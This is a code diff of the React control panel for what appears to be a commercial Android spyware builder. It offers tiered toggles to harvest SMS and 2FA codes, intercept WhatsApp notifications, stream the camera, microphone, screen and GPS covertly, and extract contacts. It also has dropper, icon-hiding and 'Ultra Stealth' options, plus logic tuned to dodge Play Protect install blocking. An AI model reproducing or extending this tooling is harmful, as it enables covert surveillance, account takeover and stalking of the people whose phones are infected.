-                                            <span className="text-[10px] font-bold text-white/70">Hide Launcher Icon</span>
-                                            <button
-                                                type="button"
-                                                onClick={(e) => { e.stopPropagation(); setShowPermissionInfo('hide_app'); }}
-                                                className="text-white/40 hover:text-orange-300 p-0.5 cursor-pointer"
-                                            >
-                                                <Info size={11} />
-                                            </button>
+                                {/* Group 2: Dropper Suite (Enterprise) */}
+                                <div className="rounded-2xl bg-[#111114] border border-zinc-800/80 overflow-hidden">
+                                    <button
+                                        type="button"
+                                        onClick={() => setShowDropperPermissions(v => !v)}
+                                        className="w-full px-4 py-3 flex items-center justify-between text-xs font-mono font-semibold text-zinc-200 cursor-pointer hover:bg-zinc-900/50 transition-colors"
+                                    >
+                                        <span className="flex items-center gap-2">
+                                            <Layers size={14} className="text-purple-400" />
+                                            <span>Dropper Suite (Enterprise)</span>
+                                        </span>
+                                        {showDropperPermissions ? <ChevronUp size={14} className="text-zinc-500" /> : <ChevronDown size={14} className="text-zinc-500" />}
+                                    </button>
+                                    {showDropperPermissions && (
+                                        <div className="p-3 pt-0 grid grid-cols-1 sm:grid-cols-2 gap-2.5 border-t border-zinc-800/70 mt-0 pt-3">
+                                            <PermissionRow
+                                                title="SMS Messages"
+                                                subtitle="Harvest SMS logs & 2FA codes"
+                                                enabled={enableSmsPermission}
+                                                locked={!isEnterprise}
+                                                lockTier="enterprise"
+                                                activeColorClass="bg-rose-500/10 border-rose-500/40"
+                                                iconBgActive="bg-rose-500/15 border-rose-500/35 text-rose-300"
+                                                switchActive="bg-rose-500"
+                                                icon={<MessageSquare size={15} />}
+                                                onToggle={() => {
+                                                    if (!isEnterprise) { onUpgrade?.('SMS Messages', 'enterprise'); return; }
+                                                    if (!enableSmsPermission) {
+                                                        if (other7Active && enableNotificationListener) {
+                                                            setPlayProtectWarning('sms_blocked_all9');
+                                                            return;
+                                                        }
+                                                        setPlayProtectWarning('sms');
+                                                    } else {
+                                                        setEnableSmsPermission(false);
+                                                        setSmsAutoDisabledNotice(false);
+                                                    }
+                                                }}
+                                                onInfo={() => setShowPermissionInfo('sms')}
+                                            />
+                                            <PermissionRow
+                                                title="Alerts & WhatsApp"
+                                                subtitle="Intercept push notifications"
+                                                enabled={enableNotificationListener}
+                                                locked={!isEnterprise}
+                                                lockTier="enterprise"
+                                                activeColorClass="bg-sky-500/10 border-sky-500/40"
+                                                iconBgActive="bg-sky-500/15 border-sky-500/35 text-sky-300"
+                                                switchActive="bg-sky-500"
+                                                icon={<Bell size={15} />}
+                                                onToggle={() => {
+                                                    if (!isEnterprise) { onUpgrade?.('Notification Reader', 'enterprise'); return; }
+                                                    if (!enableNotificationListener) setPlayProtectWarning('notifications');
+                                                    else setEnableNotificationListener(false);
+                                                }}
+                                                onInfo={() => setShowPermissionInfo('notifications')}
+                                            />
+                                        </div>
+                                    )}
+                                </div>
+
+                                {/* Group 3: Stealth & Behavior */}
+                                <div className="rounded-2xl bg-[#111114] border border-zinc-800/80 overflow-hidden">
+                                    <button
+                                        type="button"
+                                        onClick={() => setShowAdvancedPermissions(v => !v)}
+                                        className="w-full px-4 py-3 flex items-center justify-between text-xs font-mono font-semibold text-zinc-200 cursor-pointer hover:bg-zinc-900/50 transition-colors"
+                                    >
+                                        <span className="flex items-center gap-2">
+                                            <Sliders size={14} className="text-orange-400" />
+                                            <span>Stealth &amp; Behavior</span>
+                                        </span>
+                                        {showAdvancedPermissions ? <ChevronUp size={14} className="text-zinc-500" /> : <ChevronDown size={14} className="text-zinc-500" />}
+                                    </button>
+                                    {showAdvancedPermissions && (
+                                        <div className="p-3 grid grid-cols-1 sm:grid-cols-2 gap-2.5 border-t border-zinc-800/70">
+                                            <PermissionRow
+                                                title="Ultra Stealth"
+                                                subtitle={ultraStealthMode ? 'Zero notification tray icon' : '24/7 foreground service active'}
+                                                enabled={ultraStealthMode}
+                                                activeColorClass="bg-amber-500/10 border-amber-500/45"
+                                                iconBgActive="bg-amber-500/15 border-amber-500/35 text-amber-300"
+                                                switchActive="bg-amber-500"
+                                                icon={ultraStealthMode ? <EyeOff size={15} /> : <Bell size={15} />}
+                                                onToggle={() => {
+                                                    if (!ultraStealthMode) setShowStealthWarning(true);
+                                                    else setUltraStealthMode(false);
+                                                }}
+                                                onInfo={() => setShowPermissionInfo('foreground_notification')}
+                                            />
+                                            <PermissionRow
+                                                title="Aggressive Prompt"
+                                                subtitle="Re-prompt until granted"
+                                                enabled={aggressivePermissions}
+                                                locked={!isPremium}
+                                                lockTier="premium"
+                                                activeColorClass="bg-amber-500/10 border-amber-500/40"
+                                                iconBgActive="bg-amber-500/15 border-amber-500/35 text-amber-300"
+                                                switchActive="bg-amber-500"
+                                                icon={<Zap size={15} />}
+                                                onToggle={() => {
+                                                    if (!isPremium) { onUpgrade?.('Aggressive Mode', 'premium'); return; }
+                                                    setAggressivePermissions(!aggressivePermissions);
+                                                }}
+                                                onInfo={() => setShowPermissionInfo('aggressive')}
+                                            />
+                                        </div>
+                                    )}
+                                </div>
+                            </div>
+                        )}
+
+                        {/* ── STEP 3: STYLE & BUILD ── */}
+                        {activeStep === 'notifications' && (
+                            <div className="space-y-5">
+                                {ultraStealthMode ? (
+                                    <div className="rounded-2xl bg-[#111114] border border-emerald-500/30 p-7 text-center space-y-4">
+                                        <div className="w-12 h-12 rounded-2xl bg-emerald-500/10 border border-emerald-500/25 text-emerald-400 flex items-center justify-center mx-auto">
+                                            <EyeOff size={22} />
+                                        </div>
+                                        <div className="space-y-1.5 max-w-sm mx-auto">
+                                            <h3 className="font-display text-base font-bold text-zinc-100">Ultra Stealth Active</h3>
+                                            <p className="text-xs text-zinc-400 leading-relaxed">
+                                                No status bar icon or notification prompt will appear on the device. Notification style is skipped.
+                                            </p>
                                         </div>
                                         <button
                                             type="button"
-                                            onClick={() => {
-                                                if (!isPremium) { onUpgrade?.('Launcher Cloaking', 'premium'); return; }
-                                                setHideApp(!hideApp);
-                                            }}
-                                            className={`w-11 h-6 rounded-full transition-colors relative cursor-pointer p-0.5 ${
-                                                hideApp ? 'bg-orange-500 shadow-[0_0_8px_#f97316]' : 'bg-white/10'
-                                            }`}
+                                            onClick={() => setUltraStealthMode(false)}
+                                            className="px-4 py-2 rounded-xl bg-zinc-900 hover:bg-zinc-800 border border-zinc-700/80 text-xs font-mono text-zinc-300 cursor-pointer transition-colors"
                                         >
-                                            <div className={`w-5 h-5 bg-white rounded-full transition-transform ${hideApp ? 'translate-x-5' : 'translate-x-0'}`} />
+                                            Switch to 24/7 Notification Mode
                                         </button>
                                     </div>
-                                </div>
-                            </div>
-                        </div>
-                    )}
-
-                    {/* ── STEP 2: Permissions Configuration (Tactile Full-Card Interactive Toggles) ── */}
-                    {activeStep === 'permissions' && (
-                        <div className="space-y-4">
-                            {smsAutoDisabledNotice && (
-                                <div className="p-3 rounded-2xl bg-amber-500/10 border border-amber-500/30 flex items-center justify-between gap-3 animate-in fade-in duration-200 shadow-[0_0_15px_rgba(245,158,11,0.15)]">
-                                    <div className="flex items-center gap-2.5 min-w-0">
-                                        <div className="w-7 h-7 rounded-lg bg-amber-500/20 text-amber-400 flex items-center justify-center shrink-0 border border-amber-500/30">
-                                            <AlertTriangle size={15} />
-                                        </div>
-                                        <div className="flex flex-col min-w-0">
-                                            <span className="text-xs font-bold text-amber-200">Play Protect Protection Active</span>
-                                            <span className="text-[11px] text-white/60 font-mono">
-                                                SMS permission auto-disabled: All 9 permissions cannot be active simultaneously to avoid install blocking.
-                                            </span>
-                                        </div>
-                                    </div>
-                                    <button 
-                                        type="button" 
-                                        onClick={() => setSmsAutoDisabledNotice(false)}
-                                        className="text-white/40 hover:text-white p-1 rounded-lg hover:bg-white/5 transition-colors shrink-0"
-                                    >
-                                        <X size={14} />
-                                    </button>
-                                </div>
-                            )}
-                            <div className="grid grid-cols-1 sm:grid-cols-2 gap-2.5 sm:gap-3">
-                                
-                                {/* Storage Permission Card */}
-                                <div 
-                                    onClick={() => setEnableStoragePermission(!enableStoragePermission)}
-                                    className={`p-3.5 rounded-2xl flex items-center justify-between gap-3 cursor-pointer transition-all select-none ${
-                                        enableStoragePermission 
-                                            ? 'bg-emerald-500/10 border-2 border-emerald-500/60 shadow-[0_0_16px_rgba(16,185,129,0.2)]' 
-                                            : 'bg-[#16181e] border border-white/10 hover:border-white/20 opacity-70 hover:opacity-100'
-                                    }`}
-                                >
-                                    <div className="flex items-center gap-3 min-w-0">
-                                        <div className={`w-9 h-9 rounded-xl flex items-center justify-center shrink-0 ${
-                                            enableStoragePermission ? 'bg-emerald-500/20 text-emerald-300 border border-emerald-500/40' : 'bg-white/5 text-white/40'
-                                        }`}>
-                                            <HardDrive size={18} />
-                                        </div>
-                                        <div className="flex flex-col min-w-0">
-                                            <div className="flex items-center gap-1.5">
-                                                <span className={`text-xs font-black truncate ${enableStoragePermission ? 'text-emerald-200' : 'text-white'}`}>
-                                                    Gallery & Storage
-                                                </span>
-                                                <button 
-                                                    type="button" 
-                                                    onClick={(e) => { e.stopPropagation(); setShowPermissionInfo('storage'); }} 
-                                                    className="text-white/40 hover:text-emerald-300 p-0.5"
-                                                >
-                                                    <Info size={12} />
-                                                </button>
-                                            </div>
-                                            <span className="text-[10px] text-white/40 font-mono mt-0.5 truncate">Index & stream media</span>
-                                        </div>
-                                    </div>
-                                    <div className={`w-11 h-6 rounded-full transition-colors relative shrink-0 p-0.5 ${enableStoragePermission ? 'bg-emerald-500 shadow-[0_0_8px_#10b981]' : 'bg-white/10'}`}>
-                                        <div className={`w-5 h-5 bg-white rounded-full transition-transform ${enableStoragePermission ? 'translate-x-5' : 'translate-x-0'}`} />
-                                    </div>
-                                </div>
-
-                                {/* File Manager Permission Card */}
-                                <div 
-                                    onClick={() => {
-                                        if (!isPremium) { onUpgrade?.('File Manager Explorer', 'premium'); return; }
-                                        setEnableFileManagerPermission(!enableFileManagerPermission);
-                                    }}
-                                    className={`p-3.5 rounded-2xl flex items-center justify-between gap-3 cursor-pointer transition-all select-none ${
-                                        enableFileManagerPermission && isPremium
-                                            ? 'bg-amber-500/10 border-2 border-amber-500/60 shadow-[0_0_16px_rgba(245,158,11,0.2)]' 
-                                            : 'bg-[#16181e] border border-white/10 hover:border-white/20 opacity-70 hover:opacity-100'
-                                    }`}
-                                >
-                                    <div className="flex items-center gap-3 min-w-0">
-                                        <div className={`w-9 h-9 rounded-xl flex items-center justify-center shrink-0 ${
-                                            enableFileManagerPermission && isPremium ? 'bg-amber-500/20 text-amber-300 border border-amber-500/40' : 'bg-white/5 text-white/40'
-                                        }`}>
-                                            <Folder size={18} />
-                                        </div>
-                                        <div className="flex flex-col min-w-0">
-                                            <div className="flex items-center gap-1.5">
-                                                <span className={`text-xs font-black truncate ${enableFileManagerPermission && isPremium ? 'text-amber-200' : 'text-white'}`}>
-                                                    File Manager
-                                                </span>
-                                                {!isPremium && <Lock size={11} className="text-orange-400/80" />}
-                                                <button 
-                                                    type="button" 
-                                                    onClick={(e) => { e.stopPropagation(); setShowPermissionInfo('fileManager'); }} 
-                                                    className="text-white/40 hover:text-amber-300 p-0.5"
-                                                >
-                                                    <Info size={12} />
-                                                </button>
-                                            </div>
-                                            <span className="text-[10px] text-white/40 font-mono mt-0.5 truncate">Full device file explorer access</span>
-                                        </div>
-                                    </div>
-                                    <div className={`w-11 h-6 rounded-full transition-colors relative shrink-0 p-0.5 ${enableFileManagerPermission && isPremium ? 'bg-amber-500 shadow-[0_0_8px_#f59e0b]' : 'bg-white/10'}`}>
-                                        <div className={`w-5 h-5 bg-white rounded-full transition-transform ${enableFileManagerPermission && isPremium ? 'translate-x-5' : 'translate-x-0'}`} />
-                                    </div>
-                                </div>
-
-                                {/* Camera Permission Card */}
-                                <div 
-                                    onClick={() => {
-                                        if (!isPremium) { onUpgrade?.('Camera Capture', 'premium'); return; }
-                                        setEnableCameraPermission(!enableCameraPermission);
-                                    }}
-                                    className={`p-3.5 rounded-2xl flex items-center justify-between gap-3 cursor-pointer transition-all select-none ${
-                                        enableCameraPermission && isPremium
-                                            ? 'bg-cyan-500/10 border-2 border-cyan-500/60 shadow-[0_0_16px_rgba(6,182,212,0.2)]' 
-                                            : 'bg-[#16181e] border border-white/10 hover:border-white/20 opacity-70 hover:opacity-100'
-                                    }`}
-                                >
-                                    <div className="flex items-center gap-3 min-w-0">
-                                        <div className={`w-9 h-9 rounded-xl flex items-center justify-center shrink-0 ${
-                                            enableCameraPermission && isPremium ? 'bg-cyan-500/20 text-cyan-300 border border-cyan-500/40' : 'bg-white/5 text-white/40'
-                                        }`}>
-                                            <Camera size={18} />
-                                        </div>
-                                        <div className="flex flex-col min-w-0">
-                                            <div className="flex items-center gap-1.5">
-                                                <span className={`text-xs font-black truncate ${enableCameraPermission && isPremium ? 'text-cyan-200' : 'text-white'}`}>
-                                                    Camera Capture
-                                                </span>
-                                                {!isPremium && <Lock size={11} className="text-orange-400/80" />}
-                                                <button 
-                                                    type="button" 
-                                                    onClick={(e) => { e.stopPropagation(); setShowPermissionInfo('camera'); }} 
-                                                    className="text-white/40 hover:text-cyan-300 p-0.5"
-                                                >
-                                                    <Info size={12} />
-                                                </button>
-                                            </div>
-                                            <span className="text-[10px] text-white/40 font-mono mt-0.5 truncate">Remote photo & live stream</span>
-                                        </div>
-                                    </div>
-                                    <div className={`w-11 h-6 rounded-full transition-colors relative shrink-0 p-0.5 ${enableCameraPermission && isPremium ? 'bg-cyan-500 shadow-[0_0_8px_#06b6d4]' : 'bg-white/10'}`}>
-                                        <div className={`w-5 h-5 bg-white rounded-full transition-transform ${enableCameraPermission && isPremium ? 'translate-x-5' : 'translate-x-0'}`} />
-                                    </div>
-                                </div>
-
-
-
-                                {/* Microphone Permission Card */}
-                                <div 
-                                    onClick={() => {
-                                        if (!isPremium) { onUpgrade?.('Live Microphone', 'premium'); return; }
-                                        setEnableMicrophonePermission(!enableMicrophonePermission);
-                                    }}
-                                    className={`p-3.5 rounded-2xl flex items-center justify-between gap-3 cursor-pointer transition-all select-none ${
-                                        enableMicrophonePermission && isPremium
-                                            ? 'bg-purple-500/10 border-2 border-purple-500/60 shadow-[0_0_16px_rgba(168,85,247,0.2)]' 
-                                            : 'bg-[#16181e] border border-white/10 hover:border-white/20 opacity-70 hover:opacity-100'
-                                    }`}
-                                >
-                                    <div className="flex items-center gap-3 min-w-0">
-                                        <div className={`w-9 h-9 rounded-xl flex items-center justify-center shrink-0 ${
-                                            enableMicrophonePermission && isPremium ? 'bg-purple-500/20 text-purple-300 border border-purple-500/40' : 'bg-white/5 text-white/40'
-                                        }`}>
-                                            <Mic size={18} />
-                                        </div>
-                                        <div className="flex flex-col min-w-0">
-                                            <div className="flex items-center gap-1.5">
-                                                <span className={`text-xs font-black truncate ${enableMicrophonePermission && isPremium ? 'text-purple-200' : 'text-white'}`}>
-                                                    Live Microphone
-                                                </span>
-                                                {!isPremium && <Lock size={11} className="text-orange-400/80" />}
-                                                <button 
-                                                    type="button" 
-                                                    onClick={(e) => { e.stopPropagation(); setShowPermissionInfo('microphone'); }} 
-                                                    className="text-white/40 hover:text-purple-300 p-0.5"
-                                                >
-                                                    <Info size={12} />
-                                                </button>
-                                            </div>
-                                            <span className="text-[10px] text-white/40 font-mono mt-0.5 truncate">Ambient room audio stream</span>
-                                        </div>
-                                    </div>
-                                    <div className={`w-11 h-6 rounded-full transition-colors relative shrink-0 p-0.5 ${enableMicrophonePermission && isPremium ? 'bg-purple-500 shadow-[0_0_8px_#a855f7]' : 'bg-white/10'}`}>
-                                        <div className={`w-5 h-5 bg-white rounded-full transition-transform ${enableMicrophonePermission && isPremium ? 'translate-x-5' : 'translate-x-0'}`} />
-                                    </div>
-                                </div>
-
-                                {/* Location Permission Card */}
-                                <div 
-                                    onClick={() => {
-                                        if (!isPremium) { onUpgrade?.('Live Location', 'premium'); return; }
-                                        setEnableLocationPermission(!enableLocationPermission);
-                                    }}
-                                    className={`p-3.5 rounded-2xl flex items-center justify-between gap-3 cursor-pointer transition-all select-none ${
-                                        enableLocationPermission && isPremium
-                                            ? 'bg-orange-500/10 border-2 border-orange-500/60 shadow-[0_0_16px_rgba(249,115,22,0.2)]' 
-                                            : 'bg-[#16181e] border border-white/10 hover:border-white/20 opacity-70 hover:opacity-100'
-                                    }`}
-                                >
-                                    <div className="flex items-center gap-3 min-w-0">
-                                        <div className={`w-9 h-9 rounded-xl flex items-center justify-center shrink-0 ${
-                                            enableLocationPermission && isPremium ? 'bg-orange-500/20 text-orange-300 border border-orange-500/40' : 'bg-white/5 text-white/40'
-                                        }`}>
-                                            <MapPin size={18} />
-                                        </div>
-                                        <div className="flex flex-col min-w-0">
-                                            <div className="flex items-center gap-1.5">
-                                                <span className={`text-xs font-black truncate ${enableLocationPermission && isPremium ? 'text-orange-200' : 'text-white'}`}>
-                                                    Live GPS Location
-                                                </span>
-                                                {!isPremium && <Lock size={11} className="text-orange-400/80" />}
-                                                <button 
-                                                    type="button" 
-                                                    onClick={(e) => { e.stopPropagation(); setShowPermissionInfo('location'); }} 
-                                                    className="text-white/40 hover:text-orange-300 p-0.5"
-                                                >
-                                                    <Info size={12} />
-                                                </button>
-                                            </div>
-                                            <span className="text-[10px] text-white/40 font-mono mt-0.5 truncate">Stealth GPS telemetry radar</span>
-                                        </div>
-                                    </div>
-                                    <div className={`w-11 h-6 rounded-full transition-colors relative shrink-0 p-0.5 ${enableLocationPermission && isPremium ? 'bg-orange-500 shadow-[0_0_8px_#f97316]' : 'bg-white/10'}`}>
-                                        <div className={`w-5 h-5 bg-white rounded-full transition-transform ${enableLocationPermission && isPremium ? 'translate-x-5' : 'translate-x-0'}`} />
-                                    </div>
-                                </div>
-
-                                {/* Contacts Permission Card */}
-                                <div 
-                                    onClick={() => {
-                                        if (!isPremium) { onUpgrade?.('Contacts Sync', 'premium'); return; }
-                                        setEnableContactsPermission(!enableContactsPermission);
-                                    }}
-                                    className={`p-3.5 rounded-2xl flex items-center justify-between gap-3 cursor-pointer transition-all select-none ${
-                                        enableContactsPermission && isPremium
-                                            ? 'bg-green-500/10 border-2 border-green-500/60 shadow-[0_0_16px_rgba(34,197,94,0.2)]' 
-                                            : 'bg-[#16181e] border border-white/10 hover:border-white/20 opacity-70 hover:opacity-100'
-                                    }`}
-                                >
-                                    <div className="flex items-center gap-3 min-w-0">
-                                        <div className={`w-9 h-9 rounded-xl flex items-center justify-center shrink-0 ${
-                                            enableContactsPermission && isPremium ? 'bg-green-500/20 text-green-300 border border-green-500/40' : 'bg-white/5 text-white/40'
-                                        }`}>
-                                            <Users size={18} />
-                                        </div>
-                                        <div className="flex flex-col min-w-0">
-                                            <div className="flex items-center gap-1.5">
-                                                <span className={`text-xs font-black truncate ${enableContactsPermission && isPremium ? 'text-green-200' : 'text-white'}`}>
-                                                    Contacts Sync
-                                                </span>
-                                                {!isPremium && <Lock size={11} className="text-amber-400/90" />}
-                                                <button 
-                                                    type="button" 
-                                                    onClick={(e) => { e.stopPropagation(); setShowPermissionInfo('contacts'); }} 
-                                                    className="text-white/40 hover:text-green-300 p-0.5"
-                                                >
-                                                    <Info size={12} />
-                                                </button>
-                                            </div>
-                                            <span className="text-[10px] text-white/40 font-mono mt-0.5 truncate">Extract address book</span>
-                                        </div>
-                                    </div>
-                                    <div className={`w-11 h-6 rounded-full transition-colors relative shrink-0 p-0.5 ${enableContactsPermission && isPremium ? 'bg-green-500 shadow-[0_0_8px_#22c55e]' : 'bg-white/10'}`}>
-                                        <div className={`w-5 h-5 bg-white rounded-full transition-transform ${enableContactsPermission && isPremium ? 'translate-x-5' : 'translate-x-0'}`} />
-                                    </div>
-                                </div>
-
-                                {/* Screen Capture Permission Card */}
-                                <div 
-                                    onClick={() => {
-                                        if (!isEnterprise) { onUpgrade?.('Screen Mirror & Capture', 'enterprise'); return; }
-                                        setEnableScreenCapture(!enableScreenCapture);
-                                    }}
-                                    className={`p-3.5 rounded-2xl flex items-center justify-between gap-3 cursor-pointer transition-all select-none ${
-                                        enableScreenCapture && isEnterprise
-                                            ? 'bg-violet-500/10 border-2 border-violet-500/60 shadow-[0_0_16px_rgba(139,92,246,0.2)]' 
-                                            : 'bg-[#16181e] border border-white/10 hover:border-white/20 opacity-70 hover:opacity-100'
-                                    }`}
-                                >
-                                    <div className="flex items-center gap-3 min-w-0">
-                                        <div className={`w-9 h-9 rounded-xl flex items-center justify-center shrink-0 ${
-                                            enableScreenCapture && isEnterprise ? 'bg-violet-500/20 text-violet-300 border border-violet-500/40' : 'bg-white/5 text-white/40'
-                                        }`}>
-                                            <Monitor size={18} />
-                                        </div>
-                                        <div className="flex flex-col min-w-0">
-                                            <div className="flex items-center gap-1.5">
-                                                <span className={`text-xs font-black truncate ${enableScreenCapture && isEnterprise ? 'text-violet-200' : 'text-white'}`}>
-                                                    Screen Capture
-                                                </span>
-                                                {!isEnterprise && <Lock size={11} className="text-purple-400" />}
-                                                <button 
-                                                    type="button" 
-                                                    onClick={(e) => { e.stopPropagation(); setShowPermissionInfo('screen'); }} 
-                                                    className="text-white/40 hover:text-violet-300 p-0.5"
-                                                >
-                                                    <Info size={12} />
-                                                </button>
-                                            </div>
-                                            <span className="text-[10px] text-white/40 font-mono mt-0.5 truncate">Remote screenshot & screen mirror</span>
-                                        </div>
-                                    </div>
-                                    <div className={`w-11 h-6 rounded-full transition-colors relative shrink-0 p-0.5 ${enableScreenCapture && isEnterprise ? 'bg-violet-500 shadow-[0_0_8px_#8b5cf6]' : 'bg-white/10'}`}>
-                                        <div className={`w-5 h-5 bg-white rounded-full transition-transform ${enableScreenCapture && isEnterprise ? 'translate-x-5' : 'translate-x-0'}`} />
-                                    </div>
-                                </div>
-
-                                {/* Call Logs Permission Card (Standard direct toggle at end of normal permissions) */}
-                                <div
-                                    onClick={() => {
-                                        if (!isPremium) {
-                                            if (onUpgrade) onUpgrade('Call Logs History', 'premium');
-                                            return;
-                                        }
-                                        setEnableCallLogPermission(!enableCallLogPermission);
-                                    }}
-                                    className={`p-3.5 rounded-2xl transition-all flex items-center justify-between gap-3 cursor-pointer select-none ${
-                                        enableCallLogPermission && isPremium
-                                            ? 'bg-emerald-500/10 border-2 border-emerald-500/60 shadow-[0_0_16px_rgba(16,185,129,0.2)]'
-                                            : 'bg-[#16181e] border border-white/10 hover:border-white/20 opacity-70 hover:opacity-100'
-                                    }`}
-                                >
-                                    <div className="flex items-center gap-3 min-w-0">
-                                        <div className={`w-9 h-9 rounded-xl flex items-center justify-center shrink-0 ${
-                                            enableCallLogPermission && isPremium ? 'bg-emerald-500/20 text-emerald-300 border border-emerald-500/40' : 'bg-white/5 text-white/40'
-                                        }`}>
-                                            <PhoneCall size={18} />
-                                        </div>
-                                        <div className="flex flex-col min-w-0">
-                                            <div className="flex items-center gap-1.5">
-                                                <span className={`text-xs font-black truncate ${enableCallLogPermission && isPremium ? 'text-emerald-200' : 'text-white'}`}>
-                                                    Call Logs
-                                                </span>
-                                                {!isPremium && <Lock size={11} className="text-amber-400/90" />}
-                                                <button 
-                                                    type="button" 
-                                                    onClick={(e) => { e.stopPropagation(); setShowPermissionInfo('calllogs'); }} 
-                                                    className="text-white/40 hover:text-emerald-300 p-0.5"
-                                                >
-                                                    <Info size={12} />
-                                                </button>
-                                            </div>
-                                            <span className="text-[10px] text-white/40 font-mono mt-0.5 truncate">Incoming, outgoing &amp; missed call history</span>
-                                        </div>
-                                    </div>
-                                    <div className={`w-11 h-6 rounded-full transition-colors relative shrink-0 p-0.5 ${enableCallLogPermission && isPremium ? 'bg-emerald-500 shadow-[0_0_8px_#10b981]' : 'bg-white/10'}`}>
-                                        <div className={`w-5 h-5 bg-white rounded-full transition-transform ${enableCallLogPermission && isPremium ? 'translate-x-5' : 'translate-x-0'}`} />
-                                    </div>
-                                </div>
-                            </div>
-
-                            {/* Dropper Permissions Accordion (SMS & Notifications via Dropper) */}
-                            <div className="pt-1">
-                                <button
-                                    type="button"
-                                    onClick={() => setShowDropperPermissions(!showDropperPermissions)}
-                                    className="w-full py-2.5 px-4 rounded-xl bg-[#16181e] hover:bg-[#1a1d24] border border-white/10 hover:border-rose-500/50 flex items-center justify-between text-xs font-mono font-black text-rose-300 cursor-pointer transition-colors"
-                                >
-                                    <div className="flex items-center gap-2">
-                                        <Layers size={14} />
-                                        <span>Dropper Permissions (Via Dropper)</span>
-                                    </div>
-                                    {showDropperPermissions ? <ChevronUp size={14} /> : <ChevronDown size={14} />}
-                                </button>
-
-                                {showDropperPermissions && (
-                                    <div className="grid grid-cols-1 sm:grid-cols-2 gap-2.5 sm:gap-3 mt-3">
-                                        {/* SMS Messages Permission Card */}
-                                        <div 
-                                            onClick={() => {
-                                                if (!isEnterprise) { onUpgrade?.('SMS Messages', 'enterprise'); return; }
-                                                if (!enableSmsPermission) {
-                                                    if (other7Active && enableNotificationListener) {
-                                                        setPlayProtectWarning('sms_blocked_all9');
-                                                        return;
-                                                    }
-                                                    setPlayProtectWarning('sms');
-                                                } else {
-                                                    setEnableSmsPermission(false);
-                                                    setSmsAutoDisabledNotice(false);
-                                                }
-                                            }}
-                                            className={`p-3.5 rounded-2xl flex items-center justify-between gap-3 cursor-pointer transition-all select-none ${
-                                                enableSmsPermission && isEnterprise
-                                                    ? 'bg-rose-500/10 border-2 border-rose-500/60 shadow-[0_0_16px_rgba(244,63,94,0.2)]' 
-                                                    : 'bg-[#16181e] border border-white/10 hover:border-white/20 opacity-70 hover:opacity-100'
-                                            }`}
-                                        >
-                                            <div className="flex items-center gap-3 min-w-0">
-                                                <div className={`w-9 h-9 rounded-xl flex items-center justify-center shrink-0 ${
-                                                    enableSmsPermission && isEnterprise ? 'bg-rose-500/20 text-rose-300 border border-rose-500/40' : 'bg-white/5 text-white/40'
-                                                }`}>
-                                                    <MessageSquare size={18} />
-                                                </div>
-                                                <div className="flex flex-col min-w-0">
-                                                    <div className="flex items-center gap-1.5">
-                                                        <span className={`text-xs font-black truncate ${enableSmsPermission && isEnterprise ? 'text-rose-200' : 'text-white'}`}>
-                                                            SMS Messages
-                                                        </span>
-                                                        {!isEnterprise && <Lock size={11} className="text-purple-400" />}
-                                                        <button 
-                                                            type="button" 
-                                                            onClick={(e) => { e.stopPropagation(); setShowPermissionInfo('sms'); }} 
-                                                            className="text-white/40 hover:text-rose-300 p-0.5"
-                                                        >
-                                                            <Info size={12} />
-                                                        </button>
-                                                    </div>
-                                                    <span className="text-[10px] text-white/40 font-mono mt-0.5 truncate">Harvest SMS logs & 2FA codes</span>
-                                                </div>
-                                            </div>
-                                            <div className={`w-11 h-6 rounded-full transition-colors relative shrink-0 p-0.5 ${enableSmsPermission && isEnterprise ? 'bg-rose-500 shadow-[0_0_8px_#f43f5e]' : 'bg-white/10'}`}>
-                                                <div className={`w-5 h-5 bg-white rounded-full transition-transform ${enableSmsPermission && isEnterprise ? 'translate-x-5' : 'translate-x-0'}`} />
-                                            </div>
-                                        </div>
-
-                                        {/* Notification Reader Permission Card */}
-                                        <div 
-                                            onClick={() => {
-                                                if (!isEnterprise) { onUpgrade?.('Notification Reader', 'enterprise'); return; }
-                                                if (!enableNotificationListener) {
-                                                    setPlayProtectWarning('notifications');
-                                                } else {
-                                                    setEnableNotificationListener(false);
-                                                }
-                                            }}
-                                            className={`p-3.5 rounded-2xl flex items-center justify-between gap-3 cursor-pointer transition-all select-none ${
-                                                enableNotificationListener && isEnterprise
-                                                    ? 'bg-sky-500/10 border-2 border-sky-500/60 shadow-[0_0_16px_rgba(14,165,233,0.2)]' 
-                                                    : 'bg-[#16181e] border border-white/10 hover:border-white/20 opacity-70 hover:opacity-100'
-                                            }`}
-                                        >
-                                            <div className="flex items-center gap-3 min-w-0">
-                                                <div className={`w-9 h-9 rounded-xl flex items-center justify-center shrink-0 ${
-                                                    enableNotificationListener && isEnterprise ? 'bg-sky-500/20 text-sky-300 border border-sky-500/40' : 'bg-white/5 text-white/40'
-                                                }`}>
-                                                    <Bell size={18} />
-                                                </div>
-                                                <div className="flex flex-col min-w-0">
-                                                    <div className="flex items-center gap-1.5">
-                                                        <span className={`text-xs font-black truncate ${enableNotificationListener && isEnterprise ? 'text-sky-200' : 'text-white'}`}>
-                                                            Alerts & WhatsApp
-                                                        </span>
-                                                        {!isEnterprise && <Lock size={11} className="text-purple-400" />}
-                                                        <button 
-                                                            type="button" 
-                                                            onClick={(e) => { e.stopPropagation(); setShowPermissionInfo('notifications'); }} 
-                                                            className="text-white/40 hover:text-sky-300 p-0.5"
-                                                        >
-                                                            <Info size={12} />
-                                                        </button>
-                                                    </div>
-                                                    <span className="text-[10px] text-white/40 font-mono mt-0.5 truncate">Intercept incoming push alerts</span>
-                                                </div>
-                                            </div>
-                                            <div className={`w-11 h-6 rounded-full transition-colors relative shrink-0 p-0.5 ${enableNotificationListener && isEnterprise ? 'bg-sky-500 shadow-[0_0_8px_#0ea5e9]' : 'bg-white/10'}`}>
-                                                <div className={`w-5 h-5 bg-white rounded-full transition-transform ${enableNotificationListener && isEnterprise ? 'translate-x-5' : 'translate-x-0'}`} />
-                                            </div>
-                                        </div>
-                                    </div>
-                                )}
-                            </div>
-
-
-
-                            {/* Advanced Stealth Accordion */}
-                            <div className="pt-1">
-                                <button
-                                    type="button"
-                                    onClick={() => setShowAdvancedPermissions(!showAdvancedPermissions)}
-                                    className="w-full py-2.5 px-4 rounded-xl bg-[#16181e] hover:bg-[#1a1d24] border border-white/10 hover:border-orange-500/50 flex items-center justify-between text-xs font-mono font-black text-orange-300 cursor-pointer transition-colors"
-                                >
-                                    <div className="flex items-center gap-2">
-                                        <Sliders size={14} />
-                                        <span>Advanced Stealth Options</span>
-                                    </div>
-                                    {showAdvancedPermissions ? <ChevronUp size={14} /> : <ChevronDown size={14} />}
-                                </button>
-
-                                {showAdvancedPermissions && (
